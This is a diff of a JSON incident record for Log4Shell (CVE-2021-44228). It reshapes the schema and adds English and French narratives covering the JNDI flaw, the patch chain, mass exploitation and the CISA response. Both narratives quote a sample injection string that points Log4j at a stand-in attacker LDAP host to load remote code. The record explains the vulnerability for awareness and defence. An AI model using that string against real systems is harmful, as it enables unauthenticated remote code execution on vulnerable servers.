@@ -1,155 +1,76 @@
 {
-  "irf": "1.0",
-  "marking": "TLP:CLEAR",
   "id": "INC-2021-00119",
-  "url": "https://www.incidentdetails.com/en/incident/inc-2021-00119",
   "state": "published",
-  "lang": "en",
-  "title": "Log4Shell (Apache Log4j CVE-2021-44228)",
-  "summary": "A trivially exploitable remote code execution flaw in Apache Log4j 2, the ubiquitous Java logging library, scored a maximum CVSS 10.0 and exposed hundreds of millions of devices and applications worldwide to instant takeover via a single crafted log string.",
-  "dates": {
-    "disclosed": "2021-12-09",
-    "occurred": "2021-11-24",
-    "confirmed": null,
-    "published": "2021-12-09T12:00:00.000Z",
-    "updated": "2026-11-30T20:59:09.471Z"
+  "source": {
+    "key": "cb:log4shell-2021",
+    "hash": "3b74b712521f22099635aed9c21f7b4df46226db701418e5ef5c74b37042f32b"
   },
-  "claim": null,
+  "disclosedOn": "2021-12-09",
+  "occurredOn": "2021-11-24",
   "classification": {
-    "vector": "zero-day",
-    "impact": "unknown",
-    "motive": "unknown",
-    "causes": [],
     "confidence": "reported",
-    "actorType": "unknown",
+    "vector": "zero-day",
     "responseStatus": "resolved"
   },
-  "severity": {
-    "system": "ISS",
-    "version": "1.0",
-    "score": 1.1,
-    "base": 1.2,
-    "level": "low",
-    "unscored": null,
-    "parties": {
-      "people": 0.6,
-      "organisations": 0.6,
-      "society": 0
-    },
-    "harms": [
-      {
-        "party": "people",
-        "kind": "PRI",
-        "severity": 1
-      }
-    ],
-    "assurance": "R",
-    "supplemental": {
-      "AC": "U"
-    },
-    "rated": false,
-    "vector": "ISS:1.0/PB:U/PS:1/OB:L/OS:U/SB:U/SS:U/H:P-PRI1/AS:R/AC:U"
-  },
-  "harm": {
-    "data": "exposed",
-    "sensitivity": null,
-    "secrets": null,
-    "integrity": null,
-    "disrupted": null,
-    "safety": null,
-    "service": null,
-    "reach": null,
-    "downstreamOrgs": null
-  },
+  "sectors": [
+    "information"
+  ],
+  "countries": [
+    "US"
+  ],
+  "tags": [
+    "zero-day",
+    "log4shell",
+    "log4j",
+    "rce",
+    "jndi",
+    "supply-chain",
+    "open-source"
+  ],
   "victim": {
-    "id": "ORG-00824",
     "name": "Global",
-    "slug": "global",
-    "sectors": [
-      "information"
-    ],
-    "naics": [
-      "51"
-    ],
-    "countries": [
-      "US"
-    ],
-    "annualRevenueUsd": null,
-    "employees": null
+    "hq": {
+      "lat": 39.0997,
+      "lng": -94.5786,
+      "city": "Global / Apache Software Foundation"
+    }
   },
-  "actors": [],
-  "individuals": [],
-  "malware": [],
-  "products": [
+  "parties": [
     {
+      "role": "victim",
+      "ref": "ORG-00824",
+      "name": "Global"
+    },
+    {
+      "role": "exploited-product",
+      "ref": "product/apache-log4j2",
       "name": "Apache Log4j2",
-      "slug": "apache-log4j2"
+      "enriched": true
     },
     {
+      "role": "exploited-product",
+      "ref": "product/apache-software-foundation-apache-log4j2",
       "name": "Apache Software Foundation Apache Log4j2",
-      "slug": "apache-software-foundation-apache-log4j2"
+      "enriched": true
     }
   ],
-  "campaigns": [],
-  "thirdParties": [],
-  "supplyChain": {
-    "role": null,
-    "origins": [],
-    "downstream": [],
-    "downstreamTotal": 0,
-    "affected": []
-  },
-  "impact": {
-    "recordsAffected": null,
-    "peopleAffected": null,
-    "countBasis": "stated",
-    "lossUsd": null,
-    "ransomDemandedUsd": null,
-    "ransomPaidUsd": null,
-    "downtimeHours": null
-  },
-  "vulnerabilities": [
-    "CVE-2021-44228",
-    "CVE-2021-44832",
-    "CVE-2021-45046",
-    "CVE-2021-45105"
-  ],
-  "techniques": [],
-  "indicators": [],
-  "timeline": [
+  "cves": [
     {
-      "date": "2021-11-24",
-      "event": "Chen Zhaojun of the Alibaba Cloud Security Team privately reports the Log4j JNDI RCE flaw to the Apache Software Foundation."
+      "id": "CVE-2021-44228"
     },
     {
-      "date": "2021-12-09",
-      "event": "A proof-of-concept exploit for CVE-2021-44228 appears publicly (initially tied to Minecraft servers); mass scanning and exploitation begin within hours."
+      "id": "CVE-2021-44832"
     },
     {
-      "date": "2021-12-10",
-      "event": "Apache releases Log4j 2.15.0 and the CVE is published with a CVSS score of 10.0. CISA and vendors issue emergency guidance."
+      "id": "CVE-2021-45046"
     },
     {
-      "date": "2021-12-14",
-      "event": "CVE-2021-45046 is disclosed: the 2.15.0 fix is incomplete in non-default configurations. Apache releases Log4j 2.16.0, which disables JNDI by default."
-    },
-    {
-      "date": "2021-12-17",
-      "event": "CVE-2021-45105 (denial of service via recursive lookups) is disclosed; Apache releases Log4j 2.17.0."
-    },
-    {
-      "date": "2021-12-18",
-      "event": "CISA orders all U.S. federal civilian agencies to remediate Log4Shell by 24 December under Emergency Directive 22-02."
-    },
-    {
-      "date": "2021-12-28",
-      "event": "CVE-2021-44832 (RCE via attacker-controlled JDBC Appender configuration) is disclosed; Apache releases Log4j 2.17.1."
-    },
-    {
-      "date": "2022-07-11",
-      "event": "The U.S. Cyber Safety Review Board publishes its inaugural report, calling Log4Shell an \"endemic vulnerability\" likely to persist for a decade."
+      "id": "CVE-2021-45105"
     }
   ],
+  "crosswalk": {
+    "cyberbreaches": "log4shell-2021"
+  },
   "references": [
     "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
     "https://nvd.nist.gov/vuln/detail/CVE-2021-44228",
@@ -157,18 +78,87 @@
     "https://unit42.paloaltonetworks.com/apache-log4j-vulnerability-cve-2021-44228/",
     "https://www.cisa.gov/sites/default/files/publications/CSRB-Report-on-Log4-July-11-2022_508.pdf"
   ],
-  "crosswalk": {
-    "cyberbreaches": "log4shell-2021"
-  },
-  "veris": {
-    "action": [
-      "hacking"
-    ],
-    "attribute": [],
-    "actor": {
-      "variety": "external",
-      "motive": "Unknown"
+  "texts": {
+    "en": {
+      "title": "Log4Shell (Apache Log4j CVE-2021-44228)",
+      "summary": "A trivially exploitable remote code execution flaw in Apache Log4j 2, the ubiquitous Java logging library, scored a maximum CVSS 10.0 and exposed hundreds of millions of devices and applications worldwide to instant takeover via a single crafted log string.",
+      "body": "On **9 December 2021**, a proof-of-concept exploit for a flaw in **Apache Log4j 2** — one of the most widely-used logging libraries in the Java ecosystem — appeared publicly. Within hours, the internet was being scanned and exploited en masse. The vulnerability, **CVE-2021-44228**, nicknamed **Log4Shell**, scored a perfect **CVSS 10.0** and is widely regarded as one of the most severe and far-reaching software vulnerabilities ever disclosed.\n\n## The vulnerability\n\nLog4j supports a feature called **JNDI (Java Naming and Directory Interface) lookups**, allowing log messages to contain references resolved at runtime. The flaw was that an attacker could place a string like `${jndi:ldap://attacker.com/a}` into any field that an application logged — a username, a User-Agent header, a chat message, a device name. When Log4j processed that string, it would reach out to the attacker-controlled LDAP server, download a malicious Java class, and execute it. The result was **unauthenticated remote code execution** from nothing more than a logged string.\n\nAll Log4j 2 versions from **2.0-beta9 up to and including 2.14.1** were vulnerable. The flaw was discovered by **Chen Zhaojun of the Alibaba Cloud Security Team**, who reported it privately to Apache on **24 November 2021**.\n\n## Why it was so dangerous\n\nThree factors combined to make Log4Shell exceptional:\n\n1. **Ubiquity.** Log4j is embedded in countless Java applications, frameworks, and enterprise products — often as a deep transitive dependency that organisations did not know they shipped. Affected products ranged from Minecraft and Apple iCloud to VMware, Cisco, IBM, and Amazon services.\n2. **Triviality.** Exploitation required no authentication and no special tooling — a single string pasted into any logged input.\n3. **Invisibility of the dependency.** Many organisations could not even determine whether they were vulnerable, because Log4j was buried inside third-party software they could not inspect.\n\n## The patch chain\n\nThe initial fix proved incomplete, producing a cascade of follow-on CVEs:\n\n- **CVE-2021-45046** (14 Dec): the 2.15.0 fix was incomplete in non-default configurations, allowing RCE/DoS. Fixed in **2.16.0**, which disabled JNDI by default.\n- **CVE-2021-45105** (17 Dec): denial of service via uncontrolled recursive lookups. Fixed in **2.17.0**.\n- **CVE-2021-44832** (28 Dec): RCE via an attacker-controlled JDBC Appender configuration. Fixed in **2.17.1**.\n\n## Response and exploitation\n\nExploitation was immediate and broad. Cryptominers, the **Mirai** and **Muhstik** botnets, ransomware operators, and **state-sponsored groups** (later confirmed to include Iranian and Chinese actors) all weaponised the flaw. On **18 December 2021**, CISA issued **Emergency Directive 22-02**, ordering U.S. federal civilian agencies to remediate by 24 December.\n\n## Why it matters\n\nIn July 2022, the U.S. **Cyber Safety Review Board** published its first-ever report on Log4Shell, calling it an **\"endemic vulnerability\"** that would persist in unpatched systems for **up to a decade**. Log4Shell became the defining illustration of **open-source software supply-chain risk**: a single volunteer-maintained library, embedded invisibly across the global software stack, became a universal skeleton key overnight. It accelerated the adoption of **software bills of materials (SBOMs)**, dependency-scanning mandates, and the broader push — formalised in the U.S. Executive Order 14028 — to treat the security of open-source dependencies as critical infrastructure.",
+      "timeline": [
+        {
+          "date": "2021-11-24",
+          "event": "Chen Zhaojun of the Alibaba Cloud Security Team privately reports the Log4j JNDI RCE flaw to the Apache Software Foundation."
+        },
+        {
+          "date": "2021-12-09",
+          "event": "A proof-of-concept exploit for CVE-2021-44228 appears publicly (initially tied to Minecraft servers); mass scanning and exploitation begin within hours."
+        },
+        {
+          "date": "2021-12-10",
+          "event": "Apache releases Log4j 2.15.0 and the CVE is published with a CVSS score of 10.0. CISA and vendors issue emergency guidance."
+        },
+        {
+          "date": "2021-12-14",
+          "event": "CVE-2021-45046 is disclosed: the 2.15.0 fix is incomplete in non-default configurations. Apache releases Log4j 2.16.0, which disables JNDI by default."
+        },
+        {
+          "date": "2021-12-17",
+          "event": "CVE-2021-45105 (denial of service via recursive lookups) is disclosed; Apache releases Log4j 2.17.0."
+        },
+        {
+          "date": "2021-12-18",
+          "event": "CISA orders all U.S. federal civilian agencies to remediate Log4Shell by 24 December under Emergency Directive 22-02."
+        },
+        {
+          "date": "2021-12-28",
+          "event": "CVE-2021-44832 (RCE via attacker-controlled JDBC Appender configuration) is disclosed; Apache releases Log4j 2.17.1."
+        },
+        {
+          "date": "2022-07-11",
+          "event": "The U.S. Cyber Safety Review Board publishes its inaugural report, calling Log4Shell an \"endemic vulnerability\" likely to persist for a decade."
+        }
+      ]
+    },
+    "fr": {
+      "title": "Log4Shell (Apache Log4j CVE-2021-44228)",
+      "summary": "Une faille d'exécution de code à distance trivialement exploitable dans Apache Log4j 2, l'omniprésente bibliothèque de journalisation Java, a obtenu le score maximal CVSS 10.0 et exposé des centaines de millions d'appareils et d'applications dans le monde à une prise de contrôle instantanée via une simple chaîne de journalisation forgée.",
+      "body": "Le **9 décembre 2021**, un exploit de démonstration visant une faille d'**Apache Log4j 2** — l'une des bibliothèques de journalisation les plus utilisées de l'écosystème Java — est apparu publiquement. En quelques heures, Internet était massivement balayé et exploité. La vulnérabilité, **CVE-2021-44228**, surnommée **Log4Shell**, a obtenu un **CVSS parfait de 10.0** et est largement considérée comme l'une des vulnérabilités logicielles les plus graves et les plus étendues jamais divulguées.\n\n## La vulnérabilité\n\nLog4j prend en charge une fonctionnalité appelée **recherches JNDI (Java Naming and Directory Interface)**, permettant aux messages de journal de contenir des références résolues à l'exécution. La faille tenait au fait qu'un attaquant pouvait placer une chaîne telle que `${jndi:ldap://attacker.com/a}` dans n'importe quel champ journalisé par une application — un nom d'utilisateur, un en-tête User-Agent, un message de discussion, un nom d'appareil. Lorsque Log4j traitait cette chaîne, il contactait le serveur LDAP contrôlé par l'attaquant, téléchargeait une classe Java malveillante et l'exécutait. Le résultat était une **exécution de code à distance non authentifiée** à partir d'une simple chaîne journalisée.\n\nToutes les versions de Log4j 2, de la **2.0-beta9 jusqu'à la 2.14.1 incluse**, étaient vulnérables. La faille a été découverte par **Chen Zhaojun, de l'équipe de sécurité d'Alibaba Cloud**, qui l'a signalée en privé à Apache le **24 novembre 2021**.\n\n## Pourquoi elle était si dangereuse\n\nTrois facteurs combinés ont rendu Log4Shell exceptionnelle :\n\n1. **L'omniprésence.** Log4j est intégré dans d'innombrables applications, frameworks et produits d'entreprise Java — souvent en tant que dépendance transitive profonde dont les organisations ignoraient l'existence. Les produits affectés allaient de Minecraft et Apple iCloud à VMware, Cisco, IBM et aux services Amazon.\n2. **La trivialité.** L'exploitation ne nécessitait aucune authentification ni outil particulier — une simple chaîne collée dans n'importe quelle entrée journalisée.\n3. **L'invisibilité de la dépendance.** De nombreuses organisations ne pouvaient même pas déterminer si elles étaient vulnérables, car Log4j était enfoui dans des logiciels tiers qu'elles ne pouvaient pas inspecter.\n\n## La chaîne de correctifs\n\nLe correctif initial s'est révélé incomplet, produisant une cascade de CVE successives :\n\n- **CVE-2021-45046** (14 déc.) : le correctif 2.15.0 était incomplet dans les configurations non par défaut, permettant RCE/DoS. Corrigée dans la **2.16.0**, qui a désactivé JNDI par défaut.\n- **CVE-2021-45105** (17 déc.) : déni de service via des recherches récursives non contrôlées. Corrigée dans la **2.17.0**.\n- **CVE-2021-44832** (28 déc.) : RCE via une configuration de l'appender JDBC contrôlée par l'attaquant. Corrigée dans la **2.17.1**.\n\n## Réponse et exploitation\n\nL'exploitation a été immédiate et massive. Cryptomineurs, botnets **Mirai** et **Muhstik**, opérateurs de rançongiciels et **groupes étatiques** (dont on a confirmé par la suite qu'ils incluaient des acteurs iraniens et chinois) ont tous militarisé la faille. Le **18 décembre 2021**, la CISA a émis la **directive d'urgence 22-02**, ordonnant aux agences civiles fédérales américaines de remédier d'ici le 24 décembre.\n\n## Pourquoi c'est important\n\nEn juillet 2022, le **Cyber Safety Review Board** américain a publié son tout premier rapport sur Log4Shell, le qualifiant de **« vulnérabilité endémique »** qui persisterait dans les systèmes non corrigés pendant **jusqu'à une décennie**. Log4Shell est devenue l'illustration emblématique du **risque lié à la chaîne d'approvisionnement des logiciels open source** : une unique bibliothèque maintenue par des bénévoles, intégrée de façon invisible dans l'ensemble de la pile logicielle mondiale, est devenue du jour au lendemain un passe-partout universel. Elle a accéléré l'adoption des **nomenclatures logicielles (SBOM)**, des obligations d'analyse des dépendances et de l'effort plus large — formalisé dans le décret américain 14028 — visant à traiter la sécurité des dépendances open source comme une infrastructure critique.",
+      "timeline": [
+        {
+          "date": "2021-11-24",
+          "event": "Chen Zhaojun, de l'équipe de sécurité d'Alibaba Cloud, signale en privé la faille RCE JNDI de Log4j à l'Apache Software Foundation."
+        },
+        {
+          "date": "2021-12-09",
+          "event": "Un exploit de démonstration pour CVE-2021-44228 apparaît publiquement (initialement lié aux serveurs Minecraft) ; le balayage et l'exploitation de masse commencent en quelques heures."
+        },
+        {
+          "date": "2021-12-10",
+          "event": "Apache publie Log4j 2.15.0 et la CVE est publiée avec un score CVSS de 10.0. La CISA et les éditeurs émettent des directives d'urgence."
+        },
+        {
+          "date": "2021-12-14",
+          "event": "CVE-2021-45046 est divulguée : le correctif 2.15.0 est incomplet dans les configurations non par défaut. Apache publie Log4j 2.16.0, qui désactive JNDI par défaut."
+        },
+        {
+          "date": "2021-12-17",
+          "event": "CVE-2021-45105 (déni de service via des recherches récursives) est divulguée ; Apache publie Log4j 2.17.0."
+        },
+        {
+          "date": "2021-12-18",
+          "event": "La CISA ordonne à toutes les agences civiles fédérales américaines de remédier à Log4Shell d'ici le 24 décembre, en vertu de la directive d'urgence 22-02."
+        },
+        {
+          "date": "2021-12-28",
+          "event": "CVE-2021-44832 (RCE via une configuration de l'appender JDBC contrôlée par l'attaquant) est divulguée ; Apache publie Log4j 2.17.1."
+        },
+        {
+          "date": "2022-07-11",
+          "event": "Le Cyber Safety Review Board américain publie son rapport inaugural, qualifiant Log4Shell de « vulnérabilité endémique » susceptible de persister pendant une décennie."
+        }
+      ]
     }
   },
-  "license": "CC-BY-4.0"
+  "publishedAt": "2021-12-09T12:00:00.000Z",
+  "createdAt": "2026-11-27T23:26:08.325Z",
+  "updatedAt": "2026-11-30T20:59:09.471Z"
 }
